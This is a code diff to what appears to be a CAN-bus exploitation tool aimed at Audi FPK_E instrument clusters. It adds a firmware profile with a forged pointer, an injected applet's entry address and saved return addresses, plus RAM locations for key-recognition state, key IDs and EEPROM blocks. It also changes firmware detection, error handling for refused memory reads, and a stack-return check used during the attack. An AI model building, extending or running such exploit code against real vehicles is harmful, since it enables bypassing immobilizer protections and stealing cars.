@@ -641,6 +641,34 @@ FPKE_PROFILES: dict[str, dict[str, Any]] = {
         "ram_eel68_addr": 0xFEDFC7F8,
         "ram_eel69_addr": 0xFEDFBF58,
     },
+    "4192": {
+        "name": "4192",
+        "target_label": "Audi FPK_E SW 4192 (83A920800B)",
+        "block_buffer": 0xFEDEC0A4,
+        "cantp_channel": 9,
+        "cantp_ptr": 0xFEDEE038,
+        "pointer_frame": 1010,
+        "pointer_offset": 4,
+        "level_address": 0xFEDF62EB,
+        "forged_ptr": 0xFEDF62E5,
+        "template": FPKE_4320_TEMPLATE,
+        "template_sha256": FPKE_4320_TEMPLATE_SHA256,
+        "applet_entry": 0xFEDF4A00,
+        "source_param": 0xFEDF4B00,
+        "result_addr": 0xFEDF4C00,
+        "marker_addr": 0xFEDF4D00,
+        "saved_mpua3_addr": 0xFEDF4D10,
+        "saved_return": 0xFEDC3B78,
+        "caller_return": 0x0009CB62,
+        "caller_r29": 0xFEDF6398,
+        "ram_s0_addr": 0xFEDF5F1C,
+        "ram_slots_flag_addr": 0xFEDF5F51,
+        "ram_recog_state_addr": 0xFEDF5F06,
+        "ram_last_key_id_addr": 0xFEDF5E88,
+        "ram_eel67_addr": 0xFEDF5BC0,
+        "ram_eel68_addr": 0xFEDF58B4,
+        "ram_eel69_addr": 0xFEDF5014,
+    },
     "4320": {
         "name": "4320",
         "target_label": "Audi FPK_E SW 4320 (83A920700B / 83A920800B)",
@@ -897,14 +925,18 @@ def fpke_detect_sw_profile(
         return "0510"
     if sw.startswith(("0640", "0620")) or (sw.startswith("06") and pn.startswith(("5F0", "5E0", "6V0", "17A", "2GA", "2G0"))):
         return "0640"
-    if sw.startswith("4193") or (sw.startswith("41") and pn.startswith(("6F0", "2G0"))):
+    if sw.startswith("4192"):
+        return "4192"
+    if sw.startswith("4193") or (sw.startswith("41") and not pn.startswith("83A")):
         return "4193"
-    if sw.startswith(("4320", "4310")) or (sw.startswith(("41", "42", "43")) and pn.startswith("83A")):
+    if sw.startswith(("4320", "4310")) or sw.startswith(("42", "43")) or (sw.startswith("41") and pn.startswith("83A")):
         return "4320"
     if sw.startswith("5320"):
         return "5320"
-    if sw.startswith("5400") or (sw.startswith(("52", "53", "54")) and pn.startswith("83A")):
+    if sw.startswith("5400") or sw.startswith(("50", "51", "52", "53", "54", "55")):
         return "5400"
+    if sw.startswith("6"):
+        return "83a"
     if sw.startswith(("1703", "17", "16")):
         return "1703"
     if not sw:
@@ -2791,13 +2823,26 @@ def fpke_establish_level8(
 
     try:
         cflash_control = fpke_verify_level8_control(link)
-    except Exception:
+    except Exception as exc:
         with contextlib.suppress(Exception):
             link.send_frame(FPKE_ARM_ID, bytes.fromhex("0600000000000000"), extended=True)
         with contextlib.suppress(Exception):
             link.request_uds(b"\x11\x01", 0x51, timeout=0.6)
         with contextlib.suppress(Exception):
             link.request_uds(b"\x11\x03", 0x51, timeout=0.6)
+        if isinstance(exc, UdsNegativeResponse) and exc.sid == 0x23 and exc.nrc == 0x33:
+            pn_lbl = getattr(link, "_last_ident_pn", "") or "17"
+            sw_lbl = getattr(link, "_last_ident_sw", "") or ""
+            unit_ru = f"{pn_lbl} (ПО {sw_lbl})" if sw_lbl else pn_lbl
+            unit_en = f"{pn_lbl} (SW {sw_lbl})" if sw_lbl else pn_lbl
+            raise RuntimeError(
+                tr(
+                    f"Чтение памяти 0x23 отклонено панелью {unit_ru} (7F 23 33, профиль {prof_name.upper()}): "
+                    "данная версия ПО ещё не добавлена в таблицу профилей FPK_E либо часть кадров потока была потеряна на шине CAN.",
+                    f"Memory read 0x23 was refused by cluster {unit_en} (7F 23 33, profile {prof_name.upper()}): "
+                    "this firmware revision is not yet in the FPK_E profile table, or frames were dropped on the CAN bus.",
+                )
+            ) from exc
         raise
     prof = _resolve_link_profile(link)
     reporter.can_log(
@@ -2881,15 +2926,10 @@ def _applet_ram_guard(
 
     saved_return = fpke_read_memory_0x23(link, saved_ret_addr, 4)
     if saved_return != exp_caller_ret:
-        for cand_name, cand_prof in FPKE_PROFILES.items():
-            if (
-                int(cand_prof["saved_return"]) == saved_ret_addr
-                and saved_return == int(cand_prof["caller_return"]).to_bytes(4, "little")
-            ):
-                link.sw_profile = cand_name
-                prof = _resolve_link_profile(link)
-                exp_caller_ret = int(prof["caller_return"]).to_bytes(4, "little")
-                break
+        prof = _refine_link_profile_from_stack(link, force=True)
+        saved_ret_addr = int(prof["saved_return"])
+        exp_caller_ret = int(prof["caller_return"]).to_bytes(4, "little")
+        saved_return = fpke_read_memory_0x23(link, saved_ret_addr, 4)
     if saved_return != exp_caller_ret and _scan_live_saved_return(link, prof) is not None:
         prof = _resolve_link_profile(link)
         saved_ret_addr = int(prof["saved_return"])
